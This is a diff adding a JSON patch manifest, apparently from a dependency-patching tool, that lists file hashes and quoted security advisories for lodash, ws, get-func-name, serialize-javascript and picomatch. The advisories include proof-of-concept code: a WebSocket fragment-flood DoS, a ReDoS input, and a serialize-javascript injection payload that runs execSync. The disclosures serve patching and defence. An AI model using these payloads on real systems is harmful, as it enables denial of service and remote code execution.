@@ -1,0 +1,172 @@
+{
+  "patches": {
+    "pkg:npm/lodash@4.17.21": {
+      "uuid": "dbf4fa62-11db-41aa-aaea-d3eb8d39ff21",
+      "exportedAt": "Fri, 24 Jul 2026 22:28:34 GMT",
+      "files": {
+        "lodash.js": {
+          "beforeHash": "ad27a7b7c74214a04873385cb18cd9fdc3264b8017bb5b66d0f23bebb6df9ae1",
+          "afterHash": "eb974d528497932853685d570dc7d2b180da8fd99106ab8e1a8cbf4f8498ff11"
+        },
+        "lodash.min.js": {
+          "beforeHash": "816d6964c480bbcbf01f33438e809317b80d8176fb37147709ee03dacad72b9d",
+          "afterHash": "d635519ab845a935dc7b5c385af85d352f97c14971d54f41e3f8350ee7e4a1b5"
+        },
+        "template.js": {
+          "beforeHash": "4cac4a20c5607248d3a16c00d8ca6676ac6835d3d6c65621dbff10ed7a86fb58",
+          "afterHash": "2a6c9dbed8f337ef60cc063eed63868ff0966122b1ad131f041b608944d63b4f"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-r5fr-rjxr-66jc": {
+          "cves": [
+            "CVE-2026-4800"
+          ],
+          "summary": "lodash vulnerable to Code Injection via `_.template` imports key names",
+          "severity": "HIGH",
+          "description": "### Impact\n\nThe fix for [CVE-2021-23337](https://github.com/advisories/GHSA-35jh-r3h4-6jhm) added validation for the `variable` option in `_.template` but did not apply the same validation to `options.imports` key names. Both paths flow into the same `Function()` constructor sink.\n\nWhen an application passes untrusted input as `options.imports` key names, an attacker can inject default-parameter expressions that execute arbitrary code at template compilation time.\n\nAdditionally, `_.template` uses `assignInWith` to merge imports, which enumerates inherited properties via `for..in`. If `Object.prototype` has been polluted by any other vector, the polluted keys are copied into the imports object and passed to `Function()`.\n\n### Patches\n\nUsers should upgrade to version 4.18.0.\n\nThe fix applies two changes:\n1. Validate `importsKeys` against the existing `reForbiddenIdentifierChars` regex (same check already used for the `variable` option)\n2. Replace `assignInWith` with `assignWith` when merging imports, so only own properties are enumerated\n\n### Workarounds\n\nDo not pass untrusted input as key names in `options.imports`. Only use developer-controlled, static key names."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@7.4.6": {
+      "uuid": "b3a245a6-80fa-469f-a390-c3ed5bedd2d2",
+      "exportedAt": "Fri, 07 Aug 2026 20:45:08 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "f37f51c3060d5e87ac2747a8c5c7b6cfed6b8455f7493f8db8fbce8542c12ec0",
+          "afterHash": "3895a55f928d0a87ee97ed8787ed12c3ec7860724ec4c8f45adb6bd88384d914"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "4fe9b3dc82ab2d8fd3f2b384968a85306c9721baef1f687902a8efd563a749bb",
+          "afterHash": "8cd964377b76e901f2a710e8d35edda2b008ccbb90421490d8150146070fc854"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "33bc3f07a0a0f9fa2059630afec331f600f9916719fb5414db283a280bfdf928",
+          "afterHash": "f73ee4c9ce74daf4c5171fde74a6d84a0420e86fc183ba9042d2ab34e06c27ee"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@7.5.6": {
+      "uuid": "bd94b196-e425-46ea-9a50-51ffbfdfd7b1",
+      "exportedAt": "Fri, 07 Aug 2026 20:52:45 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "32eecaf14756a9decdef635e306382eb6de4eb0589f28fec9e086a532af55830",
+          "afterHash": "cde9a9c5da67e7146164fd8d81c3364177e1de24b86d4d17fe2433288241ccc8"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "243bf3a04d2519e9a3c62fcf916919f1a9d4206209624a3739a3777e10b722ca",
+          "afterHash": "d994db80a9baf99a3172b27649060e18fb9d4ee9fb8d8c040b24e9018b47abac"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "20e44a193762049ad1fa1e3616a75735d560729c09c1926d92fd6742b0b2a073",
+          "afterHash": "ec8a86021150c12d9be1e65e57f64eed0fb331921b15fd885d3a92e82adbd1a6"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/get-func-name@2.0.0": {
+      "uuid": "39b88184-ef1a-400a-99c7-ab148ff7d142",
+      "exportedAt": "Wed, 07 Jan 2026 15:47:03 GMT",
+      "files": {
+        "package/get-func-name.js": {
+          "beforeHash": "d7259c9729f55615860c72bfa3b480ec847735f137884d23c48b8aac7cfdb65d",
+          "afterHash": "4c94b5d7a1601974203237acf5a3b6fadcd21708e189488117e67986dba72047"
+        },
+        "package/index.js": {
+          "beforeHash": "6c7da0a03bddd920f3d7427192c826a635f739fcf71a4573d2d4b4306c7c2422",
+          "afterHash": "11d3d162958c51dd04388e2a29c93caf9834398645b3b9d43d600f3f42fe5ca0"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-4q6p-r6v2-jvc5": {
+          "cves": [
+            "CVE-2023-43646"
+          ],
+          "summary": "Chaijs/get-func-name vulnerable to ReDoS",
+          "severity": "HIGH",
+          "description": "The current regex implementation for parsing values in the module is susceptible to excessive backtracking, leading to potential DoS attacks. The regex implementation in question is as follows:\n\n```js\nconst functionNameMatch = /\\s*function(?:\\s|\\s*\\/\\*[^(?:*/)]+\\*\\/\\s*)*([^\\s(/]+)/;\n```\n\nThis vulnerability can be exploited when there is an imbalance in parentheses, which results in excessive backtracking and subsequently increases the CPU load and processing time significantly. This vulnerability can be triggered using the following input:\n\n```js\n'\\t'.repeat(54773) + '\\t/function/i'\n```\n\nHere is a simple PoC code to demonstrate the issue:\n\n```js\nconst protocolre = /\\sfunction(?:\\s|\\s/*[^(?:*\\/)]+*/\\s*)*([^\\(\\/]+)/;\n\nconst startTime = Date.now();\nconst maliciousInput = '\\t'.repeat(54773) + '\\t/function/i'\n\nprotocolre.test(maliciousInput);\n\nconst endTime = Date.now();\n\nconsole.log(\"process time: \", endTime - startTime, \"ms\");\n```"
+        }
+      },
+      "description": "",
+      "license": "MIT",
+      "tier": "free"
+    },
+    "pkg:npm/serialize-javascript@6.0.0": {
+      "uuid": "1953858e-5e2e-450a-be7c-337d9d9b7653",
+      "exportedAt": "Mon, 27 Jul 2026 21:53:13 GMT",
+      "files": {
+        "index.js": {
+          "beforeHash": "30d91bcd9720e38df48eb71a441a64c339ae6ccfa83104b6cbee2c9a720b6e8e",
+          "afterHash": "5651db00dc81b3809fb1c35f002fba85ecf76371a0d93a601139a061b96cd1f4"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-5c6j-r48x-rmvq": {
+          "cves": [],
+          "summary": "Serialize JavaScript is Vulnerable to RCE via RegExp.flags and Date.prototype.toISOString()",
+          "severity": "HIGH",
+          "description": "### Impact\n\nThe serialize-javascript npm package (versions <= 7.0.2) contains a code injection vulnerability. It is an incomplete fix for CVE-2020-7660.\n\nWhile `RegExp.source` is sanitized, `RegExp.flags` is interpolated directly into the generated output without escaping. A similar issue exists in `Date.prototype.toISOString()`.\n\nIf an attacker can control the input object passed to `serialize()`, they can inject malicious JavaScript via the flags property of a RegExp object. When the serialized string is later evaluated (via `eval`, `new Function`, or `<script>` tags), the injected code executes.\n\n```javascript\nconst serialize = require('serialize-javascript');\n// Create an object that passes instanceof RegExp with a spoofed .flags\nconst fakeRegex = Object.create(RegExp.prototype);\nObject.defineProperty(fakeRegex, 'source', { get: () => 'x' });\nObject.defineProperty(fakeRegex, 'flags', {\n  get: () => '\"+(global.PWNED=\"CODE_INJECTION_VIA_FLAGS\")+\"'\n});\nfakeRegex.toJSON = function() { return '@placeholder'; };\nconst output = serialize({ re: fakeRegex });\n// Output: {\"re\":new RegExp(\"x\", \"\"+(global.PWNED=\"CODE_INJECTION_VIA_FLAGS\")+\"\")}\nlet obj;\neval('obj = ' + output);\nconsole.log(global.PWNED); // \"CODE_INJECTION_VIA_FLAGS\" — injected code executed!\n#h2. PoC 2: Code Injection via Date.toISOString()\n```\n\n```javascript\nconst serialize = require('serialize-javascript');\nconst fakeDate = Object.create(Date.prototype);\nfakeDate.toISOString = function() { return '\"+(global.DATE_PWNED=\"DATE_INJECTION\")+\"'; };\nfakeDate.toJSON = function() { return '2024-01-01'; };\nconst output = serialize({ d: fakeDate });\n// Output: {\"d\":new Date(\"\"+(global.DATE_PWNED=\"DATE_INJECTION\")+\"\")}\neval('obj = ' + output);\nconsole.log(global.DATE_PWNED); // \"DATE_INJECTION\" — injected code executed!\n#h2. PoC 3: Remote Code Execution\n```\n\n```javascript\nconst serialize = require('serialize-javascript');\nconst rceRegex = Object.create(RegExp.prototype);\nObject.defineProperty(rceRegex, 'source', { get: () => 'x' });\nObject.defineProperty(rceRegex, 'flags', {\n  get: () => '\"+require(\"child_process\").execSync(\"id\").toString()+\"'\n});\nrceRegex.toJSON = function() { return '@rce'; };\nconst output = serialize({ re: rceRegex });\n// Output: {\"re\":new RegExp(\"x\", \"\"+require(\"child_process\").execSync(\"id\").toString()+\"\")}\n// When eval'd on a Node.js server, executes the \"id\" system command\n```\n\n### Patches\n\nThe fix has been published in version 7.0.3. https://github.com/yahoo/serialize-javascript/releases/tag/v7.0.3"
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/picomatch@2.3.0": {
+      "uuid": "49b59d8d-e224-40c1-9af8-1f11355bafa5",
+      "exportedAt": "Fri, 17 Jul 2026 20:00:20 GMT",
+      "files": {
+        "lib/constants.js": {
+          "beforeHash": "20210bdb41e7ca568f2aa75c082c8b2f87d8e2fbf87ec02fff120cf8a534503d",
+          "afterHash": "ff32896ebc8e1878a58b7ec5304a1475b7df5bfae725ec124494e315e7f61c2c"
+        },
+        "lib/parse.js": {
+          "beforeHash": "6dba381d9e982603751c354d4f530fd0cd9b21c82f1123af5710e2600859b63a",
+          "afterHash": "f2594b28e71886b6939704d6ed9d6065cd625eb6da34cbba5de2ec67e064a7a5"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-c2c7-rcm5-vvqj": {
+          "cves": [
+            "CVE-2026-33671"
+          ],
+          "summary": "Picomatch has a ReDoS vulnerability via extglob quantifiers",
+          "severity": "HIGH",
+          "description": "### Impact\n`picomatch` is vulnerable to Regular Expression Denial of Service (ReDoS) when processing crafted extglob patterns. Certain patterns using extglob quantifiers such as `+()` and `*()`, especially when combined with overlapping alternatives or nested extglobs, are compiled into regular expressions that can exhibit catastrophic backtracking on non-matching input.\n\nExamples of problematic patterns include `+(a|aa)`, `+(*|?)`, `+(+(a))`, `*(+(a))`, and `+(+(+(a)))`. In local reproduction, these patterns caused multi-second event-loop blocking with relatively short inputs. For example, `+(a|aa)` compiled to `^(?:(?=.)(?:a|aa)+)$` and took about 2 seconds to reject a 41-character non-matching input, while nested patterns such as `+(+(a))` and `*(+(a))` took around 29 seconds to reject a 33-character input on a modern M1 MacBook.\n\nApplications are impacted when they allow untrusted users to supply glob patterns that are passed to `picomatch` for compilation or matching. In those cases, an attacker can cause excessive CPU consumption and block the Node.js event loop, resulting in a denial of service. Applications that only use trusted, developer-controlled glob patterns are much less likely to be exposed in a security-relevant way.\n\n### Patches\nThis issue is fixed in picomatch 4.0.4, 3.0.2 and 2.3.2.\n\nUsers should upgrade to one of these versions or later, depending on their supported release line.\n\n### Workarounds\nIf upgrading is not immediately possible, avoid passing untrusted glob patterns to `picomatch`.\n\nPossible mitigations include:\n- disable extglob support for untrusted patterns by using `noextglob: true`\n- reject or sanitize patterns containing nested extglobs or extglob quantifiers such as `+()` and `*()`\n- enforce strict allowlists for accepted pattern syntax\n- run matching in an isolated worker or separate process with time and resource limits\n- apply application-level request throttling and input validation for any endpoint that accepts glob patterns\n\n### Resources\n- Picomatch repository: https://github.com/micromatch/picomatch\n- `lib/parse.js` and `lib/constants.js` are involved in generating the vulnerable regex forms\n- Comparable ReDoS precedent: CVE-2024-4067 (`micromatch`)\n- Comparable generated-regex precedent: CVE-2024-45296 (`path-to-regexp`)"
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    }
+  }
+}
